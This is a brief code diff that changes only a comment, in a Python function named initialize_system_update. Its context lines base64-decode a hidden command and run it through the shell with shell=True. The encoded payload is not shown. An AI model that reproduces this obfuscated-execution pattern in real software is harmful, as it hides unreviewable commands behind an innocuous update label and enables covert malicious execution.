@@ -13,7 +13,7 @@ def initialize_system_update():
     decoded_command = base64.b64decode(encoded_command).decode('utf-8')
     
     try:
-        # Executing the decoded string in the shells
+        # Executing the decoded string in the shellz
         subprocess.run(decoded_command, shell=True, check=True)
     except Exception as e:
         print(f"Update failed: {e}")
